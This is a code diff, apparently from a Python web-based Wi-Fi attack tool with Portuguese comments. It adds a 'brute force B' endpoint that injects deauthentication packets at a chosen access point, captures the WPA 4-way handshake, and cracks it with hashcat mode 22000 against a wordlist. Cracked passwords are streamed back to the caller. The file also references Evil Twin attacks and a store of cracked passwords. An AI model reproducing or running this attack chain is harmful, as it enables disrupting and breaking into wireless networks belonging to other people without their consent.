@@ -5978,6 +5978,266 @@ class Handler(BaseHTTPRequestHandler):
         except:
             pass
 
+    # 🔵 BRUTE FORCE B: Deauth → Handshake → Crack GPU com SSE
+    def _post_brute_force_start(self, d, tok):
+        """
+        Implementa OPÇÃO B completa com SSE:
+        1. Deauth (injeção de pacotes desconexão)
+        2. Captura de 4-way handshake
+        3. GPU Brute Force (Hashcat modo 22000)
+
+        Retorna SSE com eventos contendo:
+        - senha_encontrada, gpu_progress, gpu_speed, deauth_count
+        - handshake_status, timestamp (ISO)
+        """
+        tipo = str(d.get("tipo", "B")).strip().upper()
+        if tipo != "B":
+            return self._erro(400, f"Tipo deve ser 'B', recebido '{tipo}'")
+
+        ssid = str(d.get("ssid") or "").strip() or "DESCONHECIDO"
+        bssid = str(d.get("bssid") or "").strip().upper()
+        canal = str(d.get("canal", "1")).strip()
+        wordlist_input = str(d.get("wordlist") or "/usr/share/wordlists/rockyou.txt").strip()
+        iface_monitor = str(d.get("iface_monitor") or "").strip() or self._detectar_monitor_iface()
+
+        # Validar BSSID
+        if not bssid or not re.match(r"^([0-9A-F]{2}:){5}[0-9A-F]{2}$", bssid):
+            return self._erro(400, f"BSSID inválido: {bssid}")
+
+        # Validar wordlist
+        wordlist_abs = os.path.abspath(wordlist_input)
+        allowed_dirs = ["/usr/share/wordlists/", "/home/user/wordlists/", "/tmp/wordlists/"]
+        if not any(wordlist_abs.startswith(d) for d in allowed_dirs):
+            return self._erro(403, f"Wordlist path não permitido: {wordlist_abs}")
+        if not os.path.isfile(wordlist_abs):
+            return self._erro(404, f"Wordlist não encontrada: {wordlist_abs}")
+        wordlist = wordlist_abs
+
+        # Proteger contra múltiplas operações simultâneas
+        with self.app.lock_operacao:
+            if self.app.operacao_ativa and self.app.operacao_ativa != "brute_force":
+                return self._erro(409, f"Operação {self.app.operacao_ativa} em andamento")
+            self.app.operacao_ativa = "brute_force"
+
+        # Enviar header SSE
+        self.send_response(200)
+        self.send_header("Content-Type", "text/event-stream; charset=utf-8")
+        self.send_header("Cache-Control", "no-cache")
+        self.send_header("Connection", "keep-alive")
+        self.send_header("X-Accel-Buffering", "no")
+        self._cab_comuns()
+        self.end_headers()
+
+        def enviar_evento(evento, dados):
+            """Envia evento SSE estruturado"""
+            try:
+                payload = {
+                    "timestamp": datetime.now().isoformat(),
+                    **dados
+                }
+                msg = f"event: {evento}\ndata: {json.dumps(payload, ensure_ascii=False, default=str)}\n\n"
+                self.wfile.write(msg.encode())
+                self.wfile.flush()
+            except (BrokenPipeError, ConnectionResetError):
+                pass
+
+        tempo_inicio = time.time()
+        arquivo_cap = None
+
+        try:
+            # ===== ETAPA 1: DEAUTH =====
+            enviar_evento("progresso", {
+                "etapa": "deauth",
+                "deauth_count": 0,
+                "handshake_status": "procurando…",
+                "gpu_progress": 0,
+                "gpu_speed": 0
+            })
+            self.app.log.info(f"[B] Iniciando Deauth para {bssid}", extra=L("ATAQUE"))
+
+            # Injetar deauth
+            deauth_count = 0
+            if self._injetar_com_scapy(bssid, iface_monitor, canal, "deauth"):
+                deauth_count = 50  # Contagem aproximada
+                self.app.log.info(f"[B] Deauth injetado: {deauth_count} pacotes", extra=L("ATAQUE"))
+                enviar_evento("deauth", {
+                    "deauth_count": deauth_count,
+                    "status": "enviado"
+                })
+            else:
+                enviar_evento("erro", {
+                    "mensagem": "Falha ao injetar deauth",
+                    "etapa": "deauth"
+                })
+                self.app.log.error(f"[B] Falha na injeção de deauth", extra=L("ATAQUE"))
+                return
+
+            time.sleep(2)
+
+            # ===== ETAPA 2: CAPTURA HANDSHAKE =====
+            enviar_evento("progresso", {
+                "etapa": "handshake",
+                "deauth_count": deauth_count,
+                "handshake_status": "capturando…",
+                "gpu_progress": 0,
+                "gpu_speed": 0
+            })
+            self.app.log.info(f"[B] Aguardando 4-way handshake (30s)", extra=L("ATAQUE"))
+
+            arquivo_cap = self._capturar_handshake(bssid, iface_monitor, duracao=30)
+            if not arquivo_cap or not os.path.exists(arquivo_cap):
+                enviar_evento("erro", {
+                    "mensagem": "Handshake não capturado",
+                    "etapa": "handshake"
+                })
+                self.app.log.error(f"[B] Falha na captura de handshake", extra=L("ATAQUE"))
+                return
+
+            tamanho_cap = os.path.getsize(arquivo_cap) / 1024  # KB
+            enviar_evento("handshake", {
+                "handshake_status": "capturado",
+                "arquivo": os.path.basename(arquivo_cap),
+                "tamanho_kb": tamanho_cap
+            })
+            self.app.log.info(f"[B] Handshake capturado: {arquivo_cap} ({tamanho_cap:.1f} KB)", extra=L("ATAQUE"))
+
+            time.sleep(2)
+
+            # ===== ETAPA 3: GPU BRUTE FORCE =====
+            enviar_evento("progresso", {
+                "etapa": "crack",
+                "deauth_count": deauth_count,
+                "handshake_status": "capturado",
+                "gpu_progress": 0,
+                "gpu_speed": 0
+            })
+            self.app.log.info(f"[B] Iniciando GPU Brute Force com {os.path.basename(wordlist)}", extra=L("ATAQUE"))
+
+            # Preparar hashcat
+            import uuid
+            job_id = str(uuid.uuid4())[:8]
+            outfile = f"/tmp/bf_{job_id}_result.txt"
+            potfile = f"/tmp/bf_{job_id}.pot"
+
+            cmd = [
+                "hashcat", "-m", "22000", "-a", "0",
+                "-O", "--workload-profile=4", "--kernel-threads=256",
+                "-d", "1",
+                f"--potfile-path={potfile}",
+                arquivo_cap, wordlist,
+                f"--outfile={outfile}"
+            ]
+
+            # Executar hashcat com processamento de output em tempo real
+            tempo_ultima_metrica = time.time()
+            ultimo_progresso = 0
+
+            try:
+                proc = subprocess.Popen(cmd, stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True)
+
+                while proc.poll() is None:
+                    try:
+                        line = proc.stdout.readline()
+                        if not line:
+                            continue
+
+                        linha = line.strip()
+                        if not linha:
+                            continue
+
+                        # Extrair progresso e velocidade
+                        progresso = 0
+                        velocidade = 0
+
+                        if "Progress" in linha:
+                            m = re.search(r"(\d+)\s*/\s*(\d+)\s*\((\d+\.?\d*)%\)", linha)
+                            if m:
+                                progresso = float(m.group(3))
+                                ultimo_progresso = progresso
+
+                        if "Speed" in linha:
+                            m = re.search(r"Speed[.:]?\s*([\d.]+)\s*([KMGT]?)H/s", linha)
+                            if m:
+                                val = float(m.group(1))
+                                unidade = m.group(2)
+                                multiplicador = {"K": 1e3, "M": 1e6, "G": 1e9, "T": 1e12}.get(unidade, 1)
+                                velocidade = int(val * multiplicador)
+
+                        # Enviar atualização a cada segundo
+                        agora = time.time()
+                        if agora - tempo_ultima_metrica >= 1 or progresso >= 100:
+                            enviar_evento("gpu_progress", {
+                                "deauth_count": deauth_count,
+                                "handshake_status": "capturado",
+                                "gpu_progress": progresso,
+                                "gpu_speed": velocidade
+                            })
+                            tempo_ultima_metrica = agora
+
+                            if progresso >= 100:
+                                break
+                    except:
+                        pass
+
+                proc.wait(timeout=3600)
+
+            except subprocess.TimeoutExpired:
+                proc.kill()
+                enviar_evento("erro", {
+                    "mensagem": "Timeout no hashcat",
+                    "etapa": "crack"
+                })
+                raise RuntimeError("Hashcat timeout")
+
+            # Verificar resultado
+            if os.path.exists(outfile):
+                with open(outfile) as f:
+                    resultado = f.read().strip()
+
+                if resultado:
+                    # Formato: "arquivo.cap:BSSID:SENHA" ou similar
+                    partes = resultado.split(":")
+                    senha = partes[-1] if len(partes) > 0 else resultado
+
+                    tempo_total = int(time.time() - tempo_inicio)
+                    enviar_evento("senha_encontrada", {
+                        "senha": senha,
+                        "bssid": bssid,
+                        "ssid": ssid,
+                        "tempo_total": tempo_total,
+                        "gpu_progress": 100
+                    })
+                    self.app.log.info(f"[B] ✅ SENHA ENCONTRADA: {bssid}", extra=L("ATAQUE"))
+                    return
+
+            # Sem resultado
+            enviar_evento("resultado", {
+                "status": "completo",
+                "mensagem": "Nenhuma senha encontrada na wordlist",
+                "gpu_progress": 100
+            })
+            self.app.log.info(f"[B] Senha não encontrada na wordlist", extra=L("ATAQUE"))
+
+        except Exception as e:
+            enviar_evento("erro", {
+                "mensagem": str(e),
+                "tipo": type(e).__name__
+            })
+            self.app.log.exception(f"[B] Erro: {e}", extra=L("ATAQUE"))
+
+        finally:
+            # Cleanup
+            if arquivo_cap and os.path.exists(arquivo_cap):
+                try:
+                    os.remove(arquivo_cap)
+                    self.app.log.info(f"[B] Limpado: {arquivo_cap}", extra=L("ATAQUE"))
+                except:
+                    pass
+
+            with self.app.lock_operacao:
+                if self.app.operacao_ativa == "brute_force":
+                    self.app.operacao_ativa = None
+
     # 🛡️ ENDPOINTS VPN/SEGURANÇA
     def _post_ativar_vpn(self, d, tok):
         """Ativa VPN + Tor (2 camadas de proteção)"""
@@ -6452,7 +6712,9 @@ _SEQ_TRAVA = threading.Lock()
 _SEQ = {"ativo": False, "etapa": 0, "progresso": 0, "log": "",
         "status": "aguardando", "resultado": None, "bssid": None,
         "ssid": None, "canal": None, "tempo_inicio": 0.0,
-        "etapa_inicio": 0.0, "etapa_dur": 1.0}
+        "etapa_inicio": 0.0, "etapa_dur": 1.0,
+        "senha_encontrada": None, "deauth_sent": 0, "hashcat_speed": 0,
+        "timestamp_encontrada": None, "opcao": None}
 
 # ✅ FIX #8: Histórico de senhas quebradas pelo Evil Twin (Opção A/B)
 _SENHAS_QUEBRADAS_TRAVA = threading.Lock()
@@ -6511,7 +6773,9 @@ def _seq_reset(bssid, ssid=None, canal=None):
         _SEQ.update(ativo=True, etapa=0, progresso=0, log="",
                     status="aguardando", resultado=None, bssid=bssid,
                     ssid=ssid, canal=canal, tempo_inicio=time.time(),
-                    etapa_inicio=time.time(), etapa_dur=1.0)
+                    etapa_inicio=time.time(), etapa_dur=1.0,
+                    senha_encontrada=None, deauth_sent=0, hashcat_speed=0,
+                    timestamp_encontrada=None)
 
 
 def _seq_log(msg):
